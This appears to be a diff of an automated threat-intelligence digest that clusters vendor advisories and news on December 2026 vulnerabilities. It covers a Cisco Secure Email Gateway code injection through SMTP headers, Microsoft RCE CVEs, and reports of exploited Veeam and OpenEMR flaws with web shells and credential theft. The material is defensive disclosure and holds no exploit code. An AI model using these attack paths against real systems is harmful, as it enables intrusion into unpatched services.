-- cve_ids: CVE-2026-122613, CVE-2026-128173, CVE-2026-139925, CVE-2026-144362, CVE-2026-144363, CVE-2026-145709
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
+- threat_categories: ddos, web_shell_backdoor
+- affected_industries: critical_infrastructure
+- affected_products: Cisco
+- cve_ids: CVE-2026-131530
+- urgency_signals: preauth_unauth
+- content_type: news_report, vulnerability_disclosure
+- confidence_tier: tier_1_government, tier_5_chatter
 
 #### Primary article taxonomy
-- cve_ids: CVE-2026-128173
+- affected_industries: critical_infrastructure
+- affected_products: Cisco
+- cve_ids: CVE-2026-131530
+- urgency_signals: preauth_unauth
 - content_type: vulnerability_disclosure
 - confidence_tier: tier_5_chatter
 
 #### Summary
 
 ```
-Heap-based buffer overflow in Microsoft Exchange Online allows an unauthorized attacker to execute code over a network.
+A vulnerability in the Anti-Spam engine of Cisco AsyncOS Software for Cisco Secure Email Gateway could allow an unauthenticated, remote attacker to inject arbitrary code and execute arbitrary commands with root privileges on the underlying operating system. This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this vulnerability by sending a crafted email message that contains arbitrary code hidden in certain SMTP headers through an affected device. A successful exploit could allow the attacker to inject arbitrary code, leading to command execution with root privileges on the underlying operating system. Note: Cisco has assigned this security advisory a Security Impact Rating (SIR) of Critical rather than Medium as the score indicates. The overall impact is the result of a chain of weaknesses that are individually evaluated at most as Medium and that, if combined, could result in an attacker elevating privileges to root . Th
 ```
 
 #### Full body
 
 ```
-You need to enable JavaScript to run this app.
+Home / Cisco Security / Security Advisories Cisco Security Advisory Cisco Secure Email Gateway Code Injection Vulnerability Critical Advisory ID: cisco-sa-esa-code-inj-8zUTerfW First Published: 2026 December 9 16:00 GMT Version 1.0: Final Workarounds: No workarounds available Cisco Bug IDs: CSCwy13840 CVE-2026-131530 CWE-95 CVSS Score: Base 6.5 Click Icon to Copy Verbose Score CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N/E:X/RL:X/RC:X CVE-2026-131530 CWE-95 Download CSAF Email Summary A vulnerability in the Anti-Spam engine of Cisco AsyncOS Software for Cisco Secure Email Gateway could allow an unauthenticated, remote attacker to inject arbitrary code and execute arbitrary commands with root privileges on the underlying operating system. This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this vulnerability by sending a crafted email message that contains arbitrary code hidden in certain SMTP headers through an affected device. A successful exploit could allow the attacker to inject arbitrary code, leading to command execution with root privileges on the underlying operating system. Note: Cisco has assigned this security advisory a Security Impact Rating (SIR) of Critical rather than Medium as the score indicates. The overall impact is the result of a chain of weaknesses that are individually evaluated at most as Medium and that, if combined, could result in an attacker elevating privileges to root . The fixed software that is mentioned in this advisory blocks the whole attack chain. Cisco has released software updates that address this vulnerability. There are no workarounds that address this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW Affected Products Vulnerable Products This vulnerability affects Cisco Secure Email Gateway, both physical and virtual, regardless of device configuration, if it is running a version of the Anti-Spam engine earlier than 3.13.3-118. For information about which Cisco software releases are vulnerable, see the Fixed Software section of this advisory. Determine the Anti-Spam Engine Version To determine which version of the Anti-Spam engine is running, use the antispamstatus command at the CLI. The command takes the name of the anti-spam engine that is in use on the device: If IronPort Anti-Spam is in use, run antispamstatus ironport If Cisco Intelligent Multi-Scan is in use, run antispamstatus multiscan The following example shows a vulnerable version of the Anti-Spam engine: cisco-esa> antispamstatus ironport Component Last Update Version CASE Core Files 02 Dec 2026 18:18 (GMT +00:00) 3.13.3-107_1 CASE Utilities 02 Dec 2026 18:18 (GMT +00:00) 3.13.3-107_1 The output of antispamstatus multiscan has the same format. Products Confirmed Not Vulnerable Only products listed in the Vulnerable Products section of this advisory are known to be affected by this vulnerability. Cisco has confirmed that this vulnerability does not affect the following Cisco products: Secure Email and Web Manager Secure Web Appliance Indicators of Compromise To confirm any attempted exploitation of this vulnerability, review the system_logs using the following command: esa-appliance> grep "System Security" system_logs If the device is part of a cluster, review the logs of each cluster device. One of the log messages in the following table may be in the output. See the corresponding Recommended Action column for the next steps. Log Message Recommended Action System Security: Suspected compromise indicator was found. Contact TAC for further recommendations. Compromise detected. Follow the instructions in the Recommendations section of this advisory. System Security: Security scan did not complete. Contact TAC for further recommendations. Contact the Cisco Technical Assistance Center (TAC) for further support. System Security: No compromise
 ```
 
-#### Corroborating sources (1)
+#### Corroborating sources (2)
 
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-128173 Microsoft Exchange Online Remote Code Execution Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-128173
-  - Summary: Heap-based buffer overflow in Microsoft Exchange Online allows an unauthorized attacker to execute code over a network.
+- **Cisco PSIRT** (vendor_security_advisories)
+  - Title: Cisco Secure Email Gateway Code Injection Vulnerability
+  - Published: 2026-12-09T16:00:00+00:00
+  - Link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-esa-code-inj-8zUTerfW?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Secure%20Email%20Gateway%20Code%20Injection%20Vulnerability%26vs_k=1
+  - Summary: A vulnerability in the Anti-Spam engine of Cisco AsyncOS Software for Cisco Secure Email Gateway could allow an unauthenticated, remote attacker to inject arbitrary code and execute arbitrary commands with root privileges on the underlying operating system. This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this vulnerability by sending a crafted email message that contains arbitrary code hidden in certain SMTP headers through an affected device. A successful exploit could allow the attacker to inject arbitrary code, leading to command execution with root privileges on the underlying operating system. Note: Cisco has assigned this security advisory a Security Impact Rating (SIR) of Critical rather than Medium as the score indicates. The overall impact is the result of a chain of weaknesses that are individually evaluated at most as Medium and that, if combined, could result in an attacker elevating privileges to root . Th
+- **JPCERT/CC Blog** (government_authoritative)
+  - Title: CJDoor: A Backdoor Abusing cjdns
+  - Published: 2026-12-04T04:00:00+00:00
+  - Link: https://blogs.jpcert.or.jp/en/2026/12/cjdoor.html
+  - Summary: In July 2026, Cisco Talos published research [1] on UAT-7810, a threat actor involved in building Operational Relay Box (ORB) networks. The report describes UAT-7810's involvement in building and expanding an ORB network known as LapDogs, along with several malware...
 
-### Cluster 92677cdf4e — score 17
+### Cluster 1442bc8534 — score 17
 
-- Title: CVE-2026-70061 Windows iSCSI Remote Code Execution Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-70061
-- Fetch status: ok
-- Member count: 2
-- Corroborating source count: 1
-- Strong signals: CVE-2026-70061
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-135314, CVE-2026-70061
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-70061
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Untrusted pointer dereference in Windows iSCSI allows an unauthorized attacker to execute code over a network.
-```
-
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-70061 Windows iSCSI Remote Code Execution Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-70061
-  - Summary: Untrusted pointer dereference in Windows iSCSI allows an unauthorized attacker to execute code over a network.
-
-### Cluster 75f6461fc4 — score 17
-
-- Title: CVE-2026-135312 Windows Narrator Elevation of Privilege Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135312
-- Fetch status: ok
+- Title: NemesIIS - patch your Microsoft IIS servers immediately, (Wed, Dec 9th)
+- Source: SANS Internet Storm Center (government_authoritative)
+- Published: 2026-12-09T15:34:03+00:00
+- Link: https://isc.sans.edu/diary/rss/33592
+- Fetch status: fetch_failed:HTTPError
 - Member count: 1
 - Corroborating source count: 1
-- Strong signals: CVE-2026-135312
+- Strong signals: (none)
 
 #### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-135312
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
+- content_type: news_report
+- confidence_tier: tier_1_government
 
 #### Primary article taxonomy
-- cve_ids: CVE-2026-135312
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
+- content_type: news_report
+- confidence_tier: tier_1_government
 
 #### Summary
 
 ```
-Authentication bypass using an alternate path or channel in Windows Narrator allows an unauthorized attacker to elevate privileges with a physical attack.
-```
-
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
+EDIT: since the full RCE exploit is out, and this can be easily made wormable, we are raising Infocon to YELLOW .
 ```
 
 #### Corroborating sources (1)
 
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-135312 Windows Narrator Elevation of Privilege Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135312
-  - Summary: Authentication bypass using an alternate path or channel in Windows Narrator allows an unauthorized attacker to elevate privileges with a physical attack.
-
-### Cluster dfae7ec6d8 — score 17
-
-- Title: CVE-2026-136567 NuGet Client Remote Code Execution Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136567
-- Fetch status: ok
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-136567
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-136567
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-136567
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-External control of file name or path in NuGet Client allows an unauthorized attacker to execute code over a network.
-```
-
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-136567 NuGet Client Remote Code Execution Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136567
-  - Summary: External control of file name or path in NuGet Client allows an unauthorized attacker to execute code over a network.
-
-### Cluster 53e1cebe45 — score 17
-
-- Title: CVE-2026-136576 Visual Studio Remote Code Execution Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136576
-- Fetch status: ok
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-136576
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-136576
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-136576
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Absolute path traversal in Visual Studio allows an unauthorized attacker to execute code over a network.
-```
-
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-136576 Visual Studio Remote Code Execution Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136576
-  - Summary: Absolute path traversal in Visual Studio allows an unauthorized attacker to execute code over a network.
-
-### Cluster 5e3d83d072 — score 17
-
-- Title: CVE-2026-139922 Microsoft QUIC Remote Code Execution Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139922
-- Fetch status: ok
-- Member count: 2
-- Corroborating source count: 1
-- Strong signals: CVE-2026-139922
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-122599, CVE-2026-139922
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-139922
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Use after free in Microsoft QUIC allows an unauthorized attacker to execute code over a network.
-```
-
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-139922 Microsoft QUIC Remote Code Execution Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139922
-  - Summary: Use after free in Microsoft QUIC allows an unauthorized attacker to execute code over a network.
+- **SANS Internet Storm Center** (government_authoritative)
+  - Title: NemesIIS - patch your Microsoft IIS servers immediately, (Wed, Dec 9th)
+  - Published: 2026-12-09T15:34:03+00:00
+  - Link: https://isc.sans.edu/diary/rss/33592
+  - Summary: EDIT: since the full RCE exploit is out, and this can be easily made wormable, we are raising Infocon to YELLOW .
 
 ### Cluster 25779ecf76 — score 17
 
@@ -2941,6 +2800,252 @@ Apache Warns of Critical 9.8-Rated Submarine Vulnerability With No Patch Planned
   - Published: 2026-12-07T05:42:14+00:00
   - Link: https://thehackernews.com/2026/12/apache-warns-of-critical-98-rated.html
   - Summary: Apache has disclosed details of a critical unpatched flaw in Submarine, an end-to-end machine learning platform, that could be exploited to sidestep API access restrictions. The vulnerability, tracked as CVE-2026-129817, carries a CVSS score of 9.8. It has been described as a case of improper authentication. At a high level, the issue allows authorization rules on the API to be bypassed,
+
+### Cluster b517bffdd8 — score 16
+
+- Title: CVE-2026-128173 Microsoft Exchange Online Remote Code Execution Vulnerability
+- Source: Microsoft Security Update Guide (vendor_security_advisories)
+- Published: 2026-12-08T16:00:00+00:00
+- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-128173
+- Fetch status: ok
+- Member count: 6
+- Corroborating source count: 1
+- Strong signals: CVE-2026-128173
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-122613, CVE-2026-128173, CVE-2026-139925, CVE-2026-144362, CVE-2026-144363, CVE-2026-145709
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-128173
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Summary
+
+```
+Heap-based buffer overflow in Microsoft Exchange Online allows an unauthorized attacker to execute code over a network.
+```
+
+#### Full body
+
+```
+You need to enable JavaScript to run this app.
+```
+
+#### Corroborating sources (1)
+
+- **Microsoft Security Update Guide** (vendor_security_advisories)
+  - Title: CVE-2026-128173 Microsoft Exchange Online Remote Code Execution Vulnerability
+  - Published: 2026-12-08T16:00:00+00:00
+  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-128173
+  - Summary: Heap-based buffer overflow in Microsoft Exchange Online allows an unauthorized attacker to execute code over a network.
+
+### Cluster 92677cdf4e — score 16
+
+- Title: CVE-2026-70061 Windows iSCSI Remote Code Execution Vulnerability
+- Source: Microsoft Security Update Guide (vendor_security_advisories)
+- Published: 2026-12-08T16:00:00+00:00
+- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-70061
+- Fetch status: ok
+- Member count: 2
+- Corroborating source count: 1
+- Strong signals: CVE-2026-70061
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-135314, CVE-2026-70061
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-70061
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Summary
+
+```
+Untrusted pointer dereference in Windows iSCSI allows an unauthorized attacker to execute code over a network.
+```
+
+#### Full body
+
+```
+You need to enable JavaScript to run this app.
+```
+
+#### Corroborating sources (1)
+
+- **Microsoft Security Update Guide** (vendor_security_advisories)
+  - Title: CVE-2026-70061 Windows iSCSI Remote Code Execution Vulnerability
+  - Published: 2026-12-08T16:00:00+00:00
+  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-70061
+  - Summary: Untrusted pointer dereference in Windows iSCSI allows an unauthorized attacker to execute code over a network.
+
+### Cluster 75f6461fc4 — score 16
+
+- Title: CVE-2026-135312 Windows Narrator Elevation of Privilege Vulnerability
+- Source: Microsoft Security Update Guide (vendor_security_advisories)
+- Published: 2026-12-08T16:00:00+00:00
+- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135312
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-135312
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-135312
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-135312
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Summary
+
+```
+Authentication bypass using an alternate path or channel in Windows Narrator allows an unauthorized attacker to elevate privileges with a physical attack.
+```
+
+#### Full body
+
+```
+You need to enable JavaScript to run this app.
+```
+
+#### Corroborating sources (1)
+
+- **Microsoft Security Update Guide** (vendor_security_advisories)
+  - Title: CVE-2026-135312 Windows Narrator Elevation of Privilege Vulnerability
+  - Published: 2026-12-08T16:00:00+00:00
+  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135312
+  - Summary: Authentication bypass using an alternate path or channel in Windows Narrator allows an unauthorized attacker to elevate privileges with a physical attack.
+
+### Cluster dfae7ec6d8 — score 16
+
+- Title: CVE-2026-136567 NuGet Client Remote Code Execution Vulnerability
+- Source: Microsoft Security Update Guide (vendor_security_advisories)
+- Published: 2026-12-08T16:00:00+00:00
+- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136567
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-136567
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-136567
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-136567
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Summary
+
+```
+External control of file name or path in NuGet Client allows an unauthorized attacker to execute code over a network.
+```
+
+#### Full body
+
+```
+You need to enable JavaScript to run this app.
+```
+
+#### Corroborating sources (1)
+
+- **Microsoft Security Update Guide** (vendor_security_advisories)
+  - Title: CVE-2026-136567 NuGet Client Remote Code Execution Vulnerability
+  - Published: 2026-12-08T16:00:00+00:00
+  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136567
+  - Summary: External control of file name or path in NuGet Client allows an unauthorized attacker to execute code over a network.
+
+### Cluster 53e1cebe45 — score 16
+
+- Title: CVE-2026-136576 Visual Studio Remote Code Execution Vulnerability
+- Source: Microsoft Security Update Guide (vendor_security_advisories)
+- Published: 2026-12-08T16:00:00+00:00
+- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136576
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-136576
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-136576
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-136576
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Summary
+
+```
+Absolute path traversal in Visual Studio allows an unauthorized attacker to execute code over a network.
+```
+
+#### Full body
+
+```
+You need to enable JavaScript to run this app.
+```
+
+#### Corroborating sources (1)
+
+- **Microsoft Security Update Guide** (vendor_security_advisories)
+  - Title: CVE-2026-136576 Visual Studio Remote Code Execution Vulnerability
+  - Published: 2026-12-08T16:00:00+00:00
+  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136576
+  - Summary: Absolute path traversal in Visual Studio allows an unauthorized attacker to execute code over a network.
+
+### Cluster 5e3d83d072 — score 16
+
+- Title: CVE-2026-139922 Microsoft QUIC Remote Code Execution Vulnerability
+- Source: Microsoft Security Update Guide (vendor_security_advisories)
+- Published: 2026-12-08T16:00:00+00:00
+- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139922
+- Fetch status: ok
+- Member count: 2
+- Corroborating source count: 1
+- Strong signals: CVE-2026-139922
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-122599, CVE-2026-139922
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-139922
+- content_type: vulnerability_disclosure
+- confidence_tier: tier_5_chatter
+
+#### Summary
+
+```
+Use after free in Microsoft QUIC allows an unauthorized attacker to execute code over a network.
+```
+
+#### Full body
+
+```
+You need to enable JavaScript to run this app.
+```
+
+#### Corroborating sources (1)
+
+- **Microsoft Security Update Guide** (vendor_security_advisories)
+  - Title: CVE-2026-139922 Microsoft QUIC Remote Code Execution Vulnerability
+  - Published: 2026-12-08T16:00:00+00:00
+  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139922
+  - Summary: Use after free in Microsoft QUIC allows an unauthorized attacker to execute code over a network.
 
 ### Cluster c5e9bb9057 — score 16
 
@@ -3076,7 +3181,556 @@ Home / Cisco Security / Security Advisories Cisco Security Advisory Cisco Finess
   - Link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-finesse-ssrf-mmSuyugS?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Cisco%20Finesse%20Server-Side%20Request%20Forgery%20Vulnerability%26vs_k=1
   - Summary: A vulnerability in the web-based management interface of Cisco Finesse could allow an unauthenticated, remote attacker to conduct server-side request forgery (SSRF) attacks through an affected device. This vulnerability is due to improper input validation for specific HTTP requests. An attacker could exploit this vulnerability by sending a crafted HTTP request to an affected device. A successful exploit could allow the attacker to obtain limited sensitive information for services that are associated with the affected device. Cisco has released software updates that address this vulnerability. There are no workarounds that address this vulnerability. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-finesse-ssrf-mmSuyugS <br/>Security Impact Rating: High <br/>CVE: CVE-2026-20362
 
-### Cluster 6c12967f88 — score 15
+### Cluster c5b960fae9 — score 15
+
+- Title: Hackers Exploit 10 Veeam and OpenEMR Vulnerabilities in Active Cyberattacks
+- Source: The Hacker News (cyber_news_breach_reporting)
+- Published: 2026-12-05T11:04:59+00:00
+- Link: https://thehackernews.com/2026/12/hackers-exploit-10-veeam-and-openemr.html
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-58072
+
+#### Cluster taxonomy (union across members)
+- threat_categories: active_exploitation, credential_theft, web_shell_backdoor
+- affected_industries: healthcare
+- affected_products: Anthropic/Claude, OpenAI/ChatGPT
+- cve_ids: CVE-2026-126443, CVE-2026-24849, CVE-2026-32238, CVE-2026-58072, CVE-2026-58073
+- urgency_signals: actively_exploited, preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_4_news
+
+#### Primary article taxonomy
+- threat_categories: credential_theft, web_shell_backdoor, active_exploitation
+- affected_industries: healthcare
+- affected_products: Anthropic/Claude, OpenAI/ChatGPT
+- cve_ids: CVE-2026-58072, CVE-2026-58073, CVE-2026-24849, CVE-2026-32238, CVE-2026-126443
+- urgency_signals: actively_exploited, preauth_unauth
+- content_type: news_report
+- confidence_tier: tier_4_news
+
+#### Summary
+
+```
+The Canadian Centre for Cyber Security has warned that two now-patched security flaws impacting the Service Provider Console have come under active exploitation in the wild. The vulnerabilities, which were patched by Veeam in August 2026 in version 9.3.0.35057, are listed below - CVE-2026-58072 (CVSS score: 9.0) - A vulnerability allowing arbitrary file write on the management server, which
+```
+
+#### Full body
+
+```
+Hackers Exploit 10 Veeam and OpenEMR Vulnerabilities in Active Cyberattacks  Ravie Lakshmanan  Dec 05, 2026 Cyber Attacks / Vulnerability The Canadian Centre for Cyber Security has warned that two now-patched security flaws impacting the Service Provider Console have come under active exploitation in the wild. The vulnerabilities, which were patched by Veeam in August 2026 in version 9.3.0.35057, are listed below - CVE-2026-58072 (CVSS score: 9.0) - A vulnerability allowing arbitrary file write on the management server, which can lead to remote code execution. CVE-2026-58073 (CVSS score: 9.5) - A vulnerability allowing an unauthenticated attacker to impersonate a managed agent and obtain that agent's credentials. "Open-source reporting indicates that CVE-2026-58072 and CVE-2026-58073 are being exploited in the wild," the Cyber Centre said. There are currently no details on how the two security flaws have been exploited, and if those attacks have been successful. It's worth noting that both the vulnerabilities were added to the E.U. Known Exploited Vulnerabilities (KEV) catalogue on November 23, 2026. 8 OpenEMR Flaws Exploited Over the past month, threat actors have also been observed exploiting eight OpenEMR vulnerabilities, a day after more than 100 security flaws were publicly disclosed. According to VulnCheck, more than 1,000 OpenEMR-specific attacks have been recorded against its honeypot network starting November 9, 2026, from 12 IP addresses. The vulnerabilities are listed below - CVE-2026-24849 (CVSS score: 9.9) - Arbitrary file read CVE-2026-32238 (CVSS score: 9.1) - Command injection CVE-2026-126443 (CVSS score: 6.5) - Patient Finder authentication bypass CVE-2026-124446 (CVSS score: 8.7) - Arbitrary file read/write CVE-2026-124450 (CVSS score: 9.3) - Arbitrary file read/write CVE-2026-124469 (CVSS score: 9.4) - SQL injection CVE-2026-124488 (CVSS score: 8.6) - Encounter form bypass CVE-2026-124490 (CVSS score: 9.4) - Arbitrary file read/write "Attackers stole database credentials, deployed web shells, and executed a multi-architecture implant featuring multiple layers of persistence and an SSH backdoor," VulnCheck said. "They came equipped with private exploit tooling, multi-stage attack chains, and clear objectives: steal database credentials, plant web shells, and establish persistent access. One particularly interesting actor hosted their own payload delivery infrastructure, attempted to download shell scripts onto targets, and self-identified as an 'authorized lab' while attacking honeypots across five countries." In the web shell campaign, unknown threat actors progressed from database credential theft to web shell deployment to verification of the payload on disk, allowing the intruders to read and write arbitrary files from the server, in under four minutes. To defend against the threat, users are advised to update to version 8.5.0 , released on October 26, 2026. If immediate patching is not an option, it's essential to restrict direct internet access to the affected systems. For vulnerable instances that are publicly accessible, users are recommended to check for web shells and SSH keys. Found this article interesting? Follow us on Google News , Twitter and LinkedIn to read more exclusive content we post. SHARE      Tweet  Share  Share  Share SHARE  cyber attacks , Healthcare Security , Veeam , Vulnerability , Vulnerability Exploitation , Web Shell ⚡ Top Stories This Week How to Keep Your Security Picture Current When Attackers Move at AI Speed Foundational Doesn't Mean Easy: The Security Questions Business Leaders Should Ask About AI OpenAI and Anthropic Confirm Internet Cryptography Weaknesses Found During AI Model Testing ThreatsDay: AI Attacks Hit 100+ Firms, GPU Root Exploit, Hackers Hack Hackers + 17 More Stories GreedyRat Botnet Turns Hijacked Android TV Boxes Into Cash via Legitimate Bandwidth-Sharing Apps New Weight2Shell Attack Hides AI Backdoors That Activate on Specific Hardware Claude
+```
+
+#### Corroborating sources (1)
+
+- **The Hacker News** (cyber_news_breach_reporting)
+  - Title: Hackers Exploit 10 Veeam and OpenEMR Vulnerabilities in Active Cyberattacks
+  - Published: 2026-12-05T11:04:59+00:00
+  - Link: https://thehackernews.com/2026/12/hackers-exploit-10-veeam-and-openemr.html
+  - Summary: The Canadian Centre for Cyber Security has warned that two now-patched security flaws impacting the Service Provider Console have come under active exploitation in the wild. The vulnerabilities, which were patched by Veeam in August 2026 in version 9.3.0.35057, are listed below - CVE-2026-58072 (CVSS score: 9.0) - A vulnerability allowing arbitrary file write on the management server, which
+
+### Cluster d1fbec65da — score 14
+
+- Title: Hackers claim they leaked Liberty Mutual customers’ home photos
+- Source: Malwarebytes Blog (threat_research_primary)
+- Published: 2026-12-07T12:36:16+00:00
+- Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/hackers-claim-they-leaked-liberty-mutual-customers-home-photos
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: (none)
+
+#### Cluster taxonomy (union across members)
+- threat_categories: phishing_social_eng, ransomware_extortion
+- content_type: incident_report
+- confidence_tier: tier_1_primary_research
+
+#### Primary article taxonomy
+- threat_categories: ransomware_extortion, phishing_social_eng
+- content_type: incident_report
+- confidence_tier: tier_1_primary_research
+
+#### Summary
+
+```
+The Redwire extortion group emailed directly, while Liberty Mutual investigates a vendor that handled insurance claim photos in its app.
+```
+
+#### Full body
+
+```
+Data breaches , News Hackers claim they leaked Liberty Mutual customers’ home photos by Pieter Arntz | December 7, 2026 In this article Redwire emailed some Liberty Mutual customers claiming it leaked their insurance records and home photos You may be affected if you submitted claim photos through Liberty Mutual’s app If you get one of these emails, don’t reply, click links, or download files Extortion group Redwire is emailing Liberty Mutual customers directly, claiming it leaked their home insurance records and photos of their homes. Liberty Mutual confirmed it’s investigating a security incident involving a third-party vendor. It hasn’t confirmed what was taken or how many people are affected. Last week, we reported that the group sent similar emails to patients of mental health provider LifeStance. Liberty Mutual told BleepingComputer that the vendor handles photo uploads for homeowners’ insurance claims in its mobile app. The company says the incident is limited to customers who used that service to submit photos. Photos sent by text or email were unaffected. There was no operational impact on its systems, and it has suspended access to the vendor’s service in the app. Redwire claims the stolen records contain names, home addresses, property details and conditions, and 